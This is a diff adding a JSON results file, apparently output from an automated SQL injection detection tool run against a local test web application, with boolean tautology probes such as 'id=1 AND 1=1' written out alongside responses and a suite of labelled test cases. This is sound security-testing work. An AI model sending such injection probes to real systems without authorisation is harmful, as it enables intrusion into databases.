+      "vulnerable": false,
+      "status": "negative",
+      "block_layer": "parameterized",
+      "unresolved_reason": "",
+      "reason": "boolean true/false probes produced identical non-error responses; parameter appears parameterized/cast",
+      "canary": "sqli_probe_fb68923e",
+      "probes": 4,
+      "raw_evidence": "SQLi deterministic boolean differential verification\ncanary: sqli_probe_fb68923e\nbaseline_recovered: True (had_sql_meta=False)\ncontrol: GET http://127.0.0.1:3000/api/Quantitys/?id=1 -> HTTP 200, len=161\ntrue[numeric]: GET http://127.0.0.1:3000/api/Quantitys/?id=1+AND+1%3D1 -> HTTP 200, len=30, err=False\nfalse[numeric]: GET http://127.0.0.1:3000/api/Quantitys/?id=1+AND+1%3D2 -> HTTP 200, len=30, err=False\nverdict: negative (boolean true/false probes produced identical non-error responses; parameter appears parameterized/cast)",
+      "wire": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Quantitys/?id=1",
+          "request_body": "",
+          "status": 200,
+          "response_len": 161,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"ProductId\":1,\"id\":1,\"quantity\":66,\"limitPerUser\":5,\"createdAt\":\"2026-12-27T04:12:15.451Z\",\"updatedAt\":\"2026-12-27T04:12:15.451Z\"}]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Quantitys/?id=1",
+          "request_body": "",
+          "status": 200,
+          "response_len": 161,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"ProductId\":1,\"id\":1,\"quantity\":66,\"limitPerUser\":5,\"createdAt\":\"2026-12-27T04:12:15.451Z\",\"updatedAt\":\"2026-12-27T04:12:15.451Z\"}]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Quantitys/?id=1+AND+1%3D1",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Quantitys/?id=1+AND+1%3D2",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        }
+      ]
+    },
+    "js-version-static": {
+      "vulnerable": false,
+      "status": "negative",
+      "block_layer": "parameterized",
+      "unresolved_reason": "",
+      "reason": "boolean true/false probes produced identical non-error responses; parameter appears parameterized/cast",
+      "canary": "sqli_probe_c46bbc82",
+      "probes": 4,
+      "raw_evidence": "SQLi deterministic boolean differential verification\ncanary: sqli_probe_c46bbc82\nbaseline_recovered: True (had_sql_meta=False)\ncontrol: GET http://127.0.0.1:3000/rest/admin/application-version?id=1 -> HTTP 200, len=29\ntrue[numeric]: GET http://127.0.0.1:3000/rest/admin/application-version?id=1+AND+1%3D1 -> HTTP 200, len=29, err=False\nfalse[numeric]: GET http://127.0.0.1:3000/rest/admin/application-version?id=1+AND+1%3D2 -> HTTP 200, len=29, err=False\nverdict: negative (boolean true/false probes produced identical non-error responses; parameter appears parameterized/cast)",
+      "wire": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/admin/application-version?id=1",
+          "request_body": "",
+          "status": 200,
+          "response_len": 29,
+          "response_snippet": "{\"version\":\"20.4.0-SNAPSHOT\"}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/admin/application-version?id=1",
+          "request_body": "",
+          "status": 200,
+          "response_len": 29,
+          "response_snippet": "{\"version\":\"20.4.0-SNAPSHOT\"}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/admin/application-version?id=1+AND+1%3D1",
+          "request_body": "",
+          "status": 200,
+          "response_len": 29,
+          "response_snippet": "{\"version\":\"20.4.0-SNAPSHOT\"}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/admin/application-version?id=1+AND+1%3D2",
+          "request_body": "",
+          "status": 200,
+          "response_len": 29,
+          "response_snippet": "{\"version\":\"20.4.0-SNAPSHOT\"}"
+        }
+      ]
+    }
+  },
+  "soundness_suite_post_fix_cases": [
+    {
+      "case_id": "JS-LIKE-clean",
+      "vulnerable": true,
+      "require_confirmed": true,
+      "mutated_submission": false,
+      "status": "confirmed",
+      "block_layer": "",
+      "unresolved_reason": "",
+      "reason": "boolean string_like differential confirmed: true payload matched stable control, false payload changed response",
+      "ast_mutable": true,
+      "trace_count": 6,
+      "unique_skeletons": 3
+    },
+    {
+      "case_id": "JS-LIKE-mutated-and",
+      "vulnerable": true,
+      "require_confirmed": true,
+      "mutated_submission": true,
+      "status": "confirmed",
+      "block_layer": "",
+      "unresolved_reason": "",
+      "reason": "boolean string_like differential confirmed: true payload matched stable control, false payload changed response",
+      "ast_mutable": true,
+      "trace_count": 6,
+      "unique_skeletons": 3
+    },
+    {
+      "case_id": "JS-LIKE-mutated-paren-or",
+      "vulnerable": true,
+      "require_confirmed": true,
+      "mutated_submission": true,
+      "status": "confirmed",
+      "block_layer": "",
+      "unresolved_reason": "",
+      "reason": "boolean string_double_paren_or differential confirmed: false payload matched stable control, true tautologies returned consistent non-error response",
+      "ast_mutable": true,
+      "trace_count": 11,
+      "unique_skeletons": 6
+    },
+    {
+      "case_id": "JS-LIKE-safe-clean",
+      "vulnerable": false,
+      "require_confirmed": false,
+      "mutated_submission": false,
+      "status": "negative",
+      "block_layer": "parameterized",
+      "unresolved_reason": "",
+      "reason": "boolean true/false probes produced identical non-error responses; parameter appears parameterized/cast",
+      "ast_mutable": false,
+      "trace_count": 10,
+      "unique_skeletons": 1
+    },
+    {
+      "case_id": "JS-LIKE-safe-mutated",
+      "vulnerable": false,
+      "require_confirmed": false,
+      "mutated_submission": true,
+      "status": "negative",
+      "block_layer": "parameterized",
+      "unresolved_reason": "",
+      "reason": "boolean true/false probes produced identical non-error responses; parameter appears parameterized/cast",
+      "ast_mutable": false,
+      "trace_count": 10,
+      "unique_skeletons": 1
+    },
+    {
+      "case_id": "JS-LOGIN-clean",
+      "vulnerable": true,
+      "require_confirmed": true,
+      "mutated_submission": false,
+      "status": "confirmed",
+      "block_layer": "",
+      "unresolved_reason": "",
+      "reason": "boolean string_or differential confirmed: false payload matched stable control, true tautologies returned consistent non-error response",
+      "ast_mutable": true,
+      "trace_count": 5,
+      "unique_skeletons": 3
+    },
+    {
+      "case_id": "JS-LOGIN-mutated-leading-quote-or",
+      "vulnerable": true,
+      "require_confirmed": true,
+      "mutated_submission": true,
+      "status": "confirmed",
+      "block_layer": "",
+      "unresolved_reason": "",
+      "reason": "boolean string_or differential confirmed: false payload matched stable control, true tautologies returned consistent non-error response",
+      "ast_mutable": true,
+      "trace_count": 5,
+      "unique_skeletons": 3
+    },
+    {
+      "case_id": "JS-LOGIN-mutated-leading-quote-and",
+      "vulnerable": true,
+      "require_confirmed": true,
+      "mutated_submission": true,
+      "status": "confirmed",
+      "block_layer": "",
+      "unresolved_reason": "",
+      "reason": "boolean string_or differential confirmed: false payload matched stable control, true tautologies returned consistent non-error response",
+      "ast_mutable": true,
+      "trace_count": 5,
+      "unique_skeletons": 3
+    },
+    {
+      "case_id": "JS-LOGIN-safe-clean",
+      "vulnerable": false,
+      "require_confirmed": false,
+      "mutated_submission": false,
+      "status": "negative",
+      "block_layer": "parameterized",
+      "unresolved_reason": "",
+      "reason": "boolean true/false probes produced identical non-error responses; parameter appears parameterized/cast",
+      "ast_mutable": false,
+      "trace_count": 6,
+      "unique_skeletons": 1
+    },
+    {
+      "case_id": "JS-LOGIN-safe-mutated",
+      "vulnerable": false,
+      "require_confirmed": false,
+      "mutated_submission": true,
+      "status": "candidate",
+      "block_layer": "",
+      "unresolved_reason": "mutated_baseline_unrecoverable",
+      "reason": "mutated baseline payload could not be cleanly recovered and probes produced no differential; unresolved_reason=mutated_baseline_unrecoverable",
+      "ast_mutable": false,
+      "trace_count": 6,
+      "unique_skeletons": 1
+    },
+    {
+      "case_id": "EXOTIC-TRIPLE-PAREN-clean",
+      "vulnerable": true,
+      "require_confirmed": true,
+      "mutated_submission": false,
+      "status": "confirmed",
+      "block_layer": "",
+      "unresolved_reason": "",
+      "reason": "boolean string differential confirmed: true payload matched stable control, false payload changed response",
+      "ast_mutable": true,
+      "trace_count": 4,
+      "unique_skeletons": 2
+    },
+    {
+      "case_id": "EXOTIC-TRIPLE-PAREN-safe",
+      "vulnerable": false,
+      "require_confirmed": false,
+      "mutated_submission": false,
+      "status": "negative",
+      "block_layer": "parameterized",
+      "unresolved_reason": "",
+      "reason": "boolean true/false probes produced identical non-error responses; parameter appears parameterized/cast",
+      "ast_mutable": false,
+      "trace_count": 10,
+      "unique_skeletons": 1
+    },
+    {
+      "case_id": "EXOTIC-ERRONLY-unmatched",
+      "vulnerable": true,
+      "require_confirmed": false,
+      "mutated_submission": false,
+      "status": "candidate",
+      "block_layer": "",
+      "unresolved_reason": "syntax_error_unmatched_context",
+      "reason": "SQL/server error observed on probe without clean boolean confirmation; unresolved_reason=syntax_error_unmatched_context",
+      "ast_mutable": true,
+      "trace_count": 8,
+      "unique_skeletons": 4
+    },
+    {
+      "case_id": "EXOTIC-ERRONLY-safe",
+      "vulnerable": false,
+      "require_confirmed": false,
+      "mutated_submission": false,
+      "status": "negative",
+      "block_layer": "parameterized",
+      "unresolved_reason": "",
+      "reason": "boolean true/false probes produced identical non-error responses; parameter appears parameterized/cast",
+      "ast_mutable": false,
+      "trace_count": 14,
+      "unique_skeletons": 1
+    },
+    {
+      "case_id": "MUT-FORM-NUM-or",
+      "vulnerable": true,
+      "require_confirmed": true,
+      "mutated_submission": true,
+      "status": "confirmed",
+      "block_layer": "",
+      "unresolved_reason": "",
+      "reason": "boolean numeric differential confirmed: true payload matched stable control, false payload changed response",
+      "ast_mutable": true,
+      "trace_count": 4,
+      "unique_skeletons": 2
+    },
+    {
+      "case_id": "MUT-FORM-NUM-safe",
+      "vulnerable": false,
+      "require_confirmed": false,
+      "mutated_submission": true,
+      "status": "negative",
+      "block_layer": "parameterized",
+      "unresolved_reason": "",
+      "reason": "boolean true/false probes produced identical non-error responses; parameter appears parameterized/cast",
+      "ast_mutable": false,
+      "trace_count": 2,
+      "unique_skeletons": 1
+    },
+    {
+      "case_id": "MUT-UNION-unrecoverable",
+      "vulnerable": true,
+      "require_confirmed": false,
+      "mutated_submission": true,
+      "status": "confirmed",
+      "block_layer": "",
+      "unresolved_reason": "",
+      "reason": "boolean string_or differential confirmed: false payload matched stable control, true tautologies returned consistent non-error response",
+      "ast_mutable": true,
+      "trace_count": 11,
+      "unique_skeletons": 5
+    },
+    {
+      "case_id": "MUT-UNION-safe",
+      "vulnerable": false,
+      "require_confirmed": false,
+      "mutated_submission": true,
+      "status": "candidate",
+      "block_layer": "",
+      "unresolved_reason": "mutated_baseline_unrecoverable",
+      "reason": "mutated baseline payload could not be cleanly recovered and probes produced no differential; unresolved_reason=mutated_baseline_unrecoverable",
+      "ast_mutable": false,
+      "trace_count": 14,
+      "unique_skeletons": 1
+    },
+    {
+      "case_id": "CLASSIC-EQ-clean",
+      "vulnerable": true,
+      "require_confirmed": true,
+      "mutated_submission": false,
+      "status": "confirmed",
+      "block_layer": "",
+      "unresolved_reason": "",
+      "reason": "boolean string differential confirmed: true payload matched stable control, false payload changed response",
+      "ast_mutable": true,
+      "trace_count": 4,
+      "unique_skeletons": 2
+    },
+    {
+      "case_id": "CLASSIC-EQ-safe",
+      "vulnerable": false,
+      "require_confirmed": false,
+      "mutated_submission": false,
+      "status": "negative",
+      "block_layer": "parameterized",
+      "unresolved_reason": "",
+      "reason": "boolean true/false probes produced identical non-error responses; parameter appears parameterized/cast",
+      "ast_mutable": false,
+      "trace_count": 10,
+      "unique_skeletons": 1
+    }
+  ]
+}
